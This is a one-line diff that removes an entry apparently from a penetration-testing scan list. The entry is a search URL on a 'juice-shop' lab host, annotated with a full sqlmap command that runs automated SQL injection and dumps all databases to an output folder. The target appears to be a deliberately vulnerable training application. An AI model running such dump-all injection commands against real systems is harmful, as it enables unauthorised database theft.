@@ -1,1 +1,0 @@
-http://juice-shop:3000/rest/products/search?q=test (GET)  # /usr/local/bin/sqlmap -u http://juice-shop:3000/rest/products/search?q=test --batch --dump-all --exclude-sysdbs --output-dir=/root/output/sqlmap --random-agent
